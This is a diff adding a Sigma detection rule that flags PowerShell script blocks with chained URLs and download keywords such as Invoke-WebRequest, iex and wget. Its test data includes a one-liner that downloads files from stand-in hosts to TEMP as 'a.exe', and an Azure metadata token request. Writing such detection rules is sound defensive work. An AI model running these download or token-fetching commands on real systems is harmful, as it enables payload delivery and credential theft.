@@ -1,0 +1,35 @@
+# Converted to Sigma by rulelab from the query linked first under references.
+title: PowerShell Script Block With URL Chain
+id: 4a3f2a7d-6402-4e64-a76a-869588ec3b57
+status: test
+description: The following analytic identifies suspicious PowerShell script execution via EventCode 4104 that contains multiple URLs within a function or array. It leverages PowerShell operational logs to detect script blocks with embedded URLs, often indicative of obfuscated scripts or those attempting to download secondary payloads. This activity is significant as it may signal an attempt to execute malicious code or download additional malware. If confirmed malicious, this could lead to code execution, further system compromise, or data exfiltration. Review parallel processes and the full script block for additional context and related artifacts.
+references:
+- https://github.com/splunk/security_content/blob/develop/detections/endpoint/powershell_script_block_with_url_chain.yml
+- https://www.mandiant.com/resources/blog/tracking-evolution-gootloader-operations
+- https://thedfirreport.com/2022/05/09/seo-poisoning-a-gootloader-story/
+- https://attack.mitre.org/techniques/T1059/001/
+author: Steven Dick
+date: 2023-07-11
+license: Apache-2.0
+tags:
+- attack.t1059.001
+- attack.t1105
+logsource:
+  product: windows
+  category: ps_script
+detection:
+  selection:
+    ScriptBlockText|re|i: https?:\/\/(?:www\.)?[-a-zA-Z0-9@:%._\+~#=]{1,256}\.[a-zA-Z0-9()]{1,6}\b[-a-zA-Z0-9()@:%_\+.~#?&\/=]*["@,()#~+]+https?:\/\/
+  selection_download:
+    ScriptBlockText|re|i: Download(?:String|File|Data)|Invoke-WebRequest|Invoke-RestMethod|Net\.WebClient|Net\.WebRequest|Start-BitsTransfer|Invoke-Expression|\b(?:iwr|irm|iex|curl|wget)\b
+  condition: selection and selection_download
+level: high
+changed:
+  why: A list of package sources has two web addresses next to each other too. The script now has to download something.
+  was: 9b0b037dbb68a99f
+tests:
+  match:
+  - ScriptBlockText: '"http://a.example.com/x","http://b.example.net/y" | % { (New-Object Net.WebClient).DownloadFile($_, "$env:TEMP\a.exe") }'
+  ignore:
+  - ScriptBlockText: $sources = "https://api.nuget.org/v3/index.json","https://www.powershellgallery.com/api/v2"
+  - ScriptBlockText: $r = Invoke-WebRequest -Uri 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/' -Method GET -Headers @{Metadata="true"}
